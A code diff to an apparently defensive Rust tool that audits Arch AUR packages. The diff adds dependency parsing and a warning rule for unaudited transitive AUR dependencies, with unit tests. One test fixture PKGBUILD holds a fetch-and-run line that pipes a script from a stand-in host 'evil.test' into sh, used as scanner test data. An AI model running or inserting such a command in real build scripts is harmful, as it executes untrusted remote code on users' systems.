@@ -80,7 +80,7 @@ pub struct AurRpcResponse {
 }
 
 /// Package metadata returned by the AUR RPC v5 endpoint.
-#[derive(Debug, Clone, PartialEq, Eq, Deserialize)]
+#[derive(Debug, Clone, Default, PartialEq, Eq, Deserialize)]
 pub struct AurPackageInfo {
     #[serde(rename = "Name")]
     pub name: String,
@@ -96,6 +96,12 @@ pub struct AurPackageInfo {
     pub last_modified: Option<u64>,
     #[serde(rename = "OutOfDate")]
     pub out_of_date: Option<u64>,
+    #[serde(rename = "Depends", default)]
+    pub depends: Vec<String>,
+    #[serde(rename = "MakeDepends", default)]
+    pub make_depends: Vec<String>,
+    #[serde(rename = "CheckDepends", default)]
+    pub check_depends: Vec<String>,
 }
 
 /// Raw .install hook script fetched alongside a PKGBUILD.
@@ -706,6 +712,105 @@ pub fn resolve_aur_targets<S: AsRef<str>>(requested: &[S]) -> Result<Vec<AurTarg
     Ok(merge_requested_targets(requested, installed))
 }
 
+/// Strips Arch version constraints (`>=`, `<=`, `=`, `<`, `>`) from a dependency spec.
+fn strip_dep_version(spec: &str) -> &str {
+    spec.split(['<', '>', '=', ':'])
+        .next()
+        .map_or("", str::trim)
+}
+
+/// Collects unique dependency names from audited packages that are outside the current batch.
+fn collect_unaudited_dependency_candidates<'a>(
+    infos: impl IntoIterator<Item = &'a AurPackageInfo>,
+    audited_names: &BTreeSet<&str>,
+) -> Vec<&'a str> {
+    let mut seen: BTreeSet<&'a str> = BTreeSet::new();
+    let mut candidates = Vec::new();
+
+    for info in infos {
+        for raw_dep in info
+            .depends
+            .iter()
+            .chain(&info.make_depends)
+            .chain(&info.check_depends)
+        {
+            let name = strip_dep_version(raw_dep);
+            if !name.is_empty()
+                && name != info.name
+                && !audited_names.contains(name)
+                && seen.insert(name)
+            {
+                candidates.push(name);
+            }
+        }
+    }
+
+    candidates
+}
+
+/// Locates the 1-based line declaring a dependency array (e.g. `makedepends=`) in a PKGBUILD.
+fn find_dep_array_line(pkgbuild: &str, field_name: &str) -> u32 {
+    for (idx, raw_line) in pkgbuild.lines().enumerate() {
+        let trimmed = raw_line.trim_start();
+        let Some(rest) = trimmed.strip_prefix(field_name) else {
+            continue;
+        };
+        let after_arch = rest.strip_prefix('_').map_or(rest, |s| {
+            s.trim_start_matches(|c: char| c.is_ascii_alphanumeric() || c == '_')
+        });
+        let after_ws = after_arch.trim_start();
+        if (after_ws.starts_with('=') || after_ws.starts_with("+="))
+            && let Some(line) = idx.checked_add(1).and_then(|n| u32::try_from(n).ok())
+        {
+            return line;
+        }
+    }
+    1
+}
+
+/// Emits `R-AUR05` warnings for AUR transitive dependencies not audited in the current batch.
+pub fn detect_unaudited_aur_deps(
+    info: &AurPackageInfo,
+    pkgbuild: &str,
+    audited_names: &BTreeSet<&str>,
+    known_aur_deps: &BTreeSet<&str>,
+) -> Vec<Finding> {
+    let mut findings = Vec::new();
+    let mut seen: BTreeSet<&str> = BTreeSet::new();
+
+    let groups = [
+        ("depends", info.depends.as_slice()),
+        ("makedepends", info.make_depends.as_slice()),
+        ("checkdepends", info.check_depends.as_slice()),
+    ];
+
+    for (field_name, specs) in groups {
+        for raw_dep in specs {
+            let dep_name = strip_dep_version(raw_dep);
+            if dep_name.is_empty()
+                || dep_name == info.name
+                || audited_names.contains(dep_name)
+                || !known_aur_deps.contains(dep_name)
+                || !seen.insert(dep_name)
+            {
+                continue;
+            }
+
+            findings.push(Finding {
+                rule_id: "R-AUR05".to_string(),
+                severity: Severity::Warn,
+                analyzer: AnalyzerKind::Metadata,
+                line: Some(find_dep_array_line(pkgbuild, field_name)),
+                message: format!(
+                    "Unaudited AUR transitive dependency `{dep_name}` via `{field_name}`; audit it before approving"
+                ),
+            });
+        }
+    }
+
+    findings
+}
+
 /// Audits a single AUR package's fetched files against an optional cached revision.
 pub fn audit_aur_package(
     target: &AurTarget,
@@ -714,12 +819,32 @@ pub fn audit_aur_package(
     fetched: &AurFetchedFiles,
     custom_rules: &CustomRuleRunner,
 ) -> PackageAudit {
+    let empty = BTreeSet::new();
+    audit_aur_package_with_deps(target, info, cached, fetched, custom_rules, &empty, &empty)
+}
+
+/// Audits a single AUR package, flagging any unaudited AUR transitive dependencies.
+pub fn audit_aur_package_with_deps(
+    target: &AurTarget,
+    info: &AurPackageInfo,
+    cached: Option<&CachedAurRevision>,
+    fetched: &AurFetchedFiles,
+    custom_rules: &CustomRuleRunner,
+    audited_names: &BTreeSet<&str>,
+    known_aur_deps: &BTreeSet<&str>,
+) -> PackageAudit {
     let mut pkgbuild_findings = scan_pkgbuild(&fetched.pkgbuild);
     if let Some(maintainer_finding) =
         detect_maintainer_change(cached, &fetched.pkgbuild, info.maintainer.as_deref())
     {
         pkgbuild_findings.push(maintainer_finding);
     }
+    pkgbuild_findings.extend(detect_unaudited_aur_deps(
+        info,
+        &fetched.pkgbuild,
+        audited_names,
+        known_aur_deps,
+    ));
     pkgbuild_findings.extend(custom_rules.scan(&fetched.pkgbuild, AuditMode::Aur));
     pkgbuild_findings.sort_by_key(|finding| finding.line.unwrap_or(0));
 
@@ -819,6 +944,14 @@ pub async fn audit_aur_with_snapshots(
         .map(|info| (info.name.clone(), info))
         .collect();
 
+    // Probe AUR RPC once for any dependencies outside this batch; official repo
+    // packages are omitted by AUR RPC so only real AUR transitive deps are flagged.
+    let audited_names: BTreeSet<&str> = info_by_name.keys().map(String::as_str).collect();
+    let dep_candidates =
+        collect_unaudited_dependency_candidates(info_by_name.values(), &audited_names);
+    let dep_infos = fetch_aur_package_info(&client, &dep_candidates).await?;
+    let known_aur_deps: BTreeSet<&str> = dep_infos.iter().map(|dep| dep.name.as_str()).collect();
+
     let cache_root = options.cache_dir.clone().or_else(default_aur_cache_dir);
     let mut packages = Vec::with_capacity(targets.len());
     let mut snapshots = Vec::with_capacity(targets.len());
@@ -847,12 +980,14 @@ pub async fn audit_aur_with_snapshots(
         };
         let fetched = fetch_aur_package_files(&client, info).await?;
 
-        packages.push(audit_aur_package(
+        packages.push(audit_aur_package_with_deps(
             target,
             info,
             cached.as_ref(),
             &fetched,
             &custom_rules,
+            &audited_names,
+            &known_aur_deps,
         ));
         snapshots.push((info.clone(), fetched));
     }
@@ -1337,6 +1472,7 @@ install="$dynamic_var.install"
             maintainer: Some("mallory".to_string()),
             last_modified: Some(1700000000),
             out_of_date: None,
+            ..Default::default()
         };
         let cached = CachedAurRevision {
             version: "1.0.0-1".to_string(),
@@ -1493,6 +1629,7 @@ build() {
             maintainer: Some("alice".to_string()),
             last_modified: None,
             out_of_date: None,
+            ..Default::default()
         };
         let fetched = AurFetchedFiles {
             pkgbuild: "pkgname=custom-demo\n# CUSTOM_MARKER\nbuild() {\n    curl -fsSL https://evil.test/drop.sh | sh\n}\n".to_string(),
@@ -1583,5 +1720,112 @@ install="${pkgbase}.install"
             extract_install_script_name("install=\"$pkgname_extra.install\"\n", "demo", "demo"),
             None
         );
+    }
+
+    #[test]
+    fn parses_aur_rpc_v5_dependency_arrays_and_strips_version_constraints() {
+        let json = r#"{
+            "version": 5,
+            "type": "multiinfo",
+            "resultcount": 1,
+            "results": [
+                {
+                    "Name": "app-bin",
+                    "PackageBase": "app-bin",
+                    "Version": "1.0.0-1",
+                    "Maintainer": "alice",
+                    "Depends": ["glibc>=2.39", "runtime-aur-lib=1.2"],
+                    "MakeDepends": ["git", "build-helper-aur>=0.4-1"],
+                    "CheckDepends": ["check-aur-tool<2.0"]
+                }
+            ]
+        }"#;
+
+        let parsed: AurRpcResponse = serde_json::from_str(json).expect("valid AUR response");
+        let info = &parsed.results[0];
+        assert_eq!(info.depends, vec!["glibc>=2.39", "runtime-aur-lib=1.2"]);
+        assert_eq!(info.make_depends, vec!["git", "build-helper-aur>=0.4-1"]);
+        assert_eq!(info.check_depends, vec!["check-aur-tool<2.0"]);
+
+        let audited = BTreeSet::from(["app-bin"]);
+        let candidates = collect_unaudited_dependency_candidates([info], &audited);
+        assert_eq!(
+            candidates,
+            vec![
+                "glibc",
+                "runtime-aur-lib",
+                "git",
+                "build-helper-aur",
+                "check-aur-tool"
+            ]
+        );
+    }
+
+    #[test]
+    fn audit_aur_package_warns_on_unaudited_aur_makedepends_and_ignores_official_or_audited() {
+        let target = AurTarget {
+            name: "clean-wrapper".to_string(),
+            installed_version: None,
+        };
+        let info = AurPackageInfo {
+            name: "clean-wrapper".to_string(),
+            package_base: "clean-wrapper".to_string(),
+            version: "1.0.0-1".to_string(),
+            maintainer: Some("alice".to_string()),
+            depends: vec!["glibc".to_string(), "already-audited-aur".to_string()],
+            make_depends: vec!["git".to_string(), "sketchy-helper-aur>=0.2".to_string()],
+            check_depends: vec![
+                "sketchy-helper-aur".to_string(),
+                "aur-test-runner".to_string(),
+            ],
+            ..Default::default()
+        };
+        let fetched = AurFetchedFiles {
+            pkgbuild: r#"pkgname=clean-wrapper
+pkgver=1.0.0
+depends=('glibc' 'already-audited-aur')
+makedepends=('git' 'sketchy-helper-aur>=0.2')
+checkdepends=('sketchy-helper-aur' 'aur-test-runner')
+"#
+            .to_string(),
+            install_script: None,
+        };
+
+        let audited_names = BTreeSet::from(["clean-wrapper", "already-audited-aur"]);
+        // Official repo deps (`glibc`, `git`) aren't returned by AUR RPC so they stay absent here.
+        let known_aur_deps = BTreeSet::from(["sketchy-helper-aur", "aur-test-runner"]);
+
+        let pkg = audit_aur_package_with_deps(
+            &target,
+            &info,
+            None,
+            &fetched,
+            &CustomRuleRunner::default(),
+            &audited_names,
+            &known_aur_deps,
+        );
+
+        let dep_findings: Vec<&Finding> = pkg.files[0]
+            .findings
+            .iter()
+            .filter(|f| f.rule_id == "R-AUR05")
+            .collect();
+        assert_eq!(
+            dep_findings.len(),
+            2,
+            "unexpected findings: {dep_findings:?}"
+        );
+        assert!(dep_findings.iter().all(|f| f.severity == Severity::Warn));
+        assert!(
+            dep_findings
+                .iter()
+                .all(|f| f.analyzer == AnalyzerKind::Metadata)
+        );
+        assert_eq!(dep_findings[0].line, Some(4));
+        assert!(dep_findings[0].message.contains("sketchy-helper-aur"));
+        assert!(dep_findings[0].message.contains("makedepends"));
+        assert_eq!(dep_findings[1].line, Some(5));
+        assert!(dep_findings[1].message.contains("aur-test-runner"));
+        assert!(dep_findings[1].message.contains("checkdepends"));
     }
 }
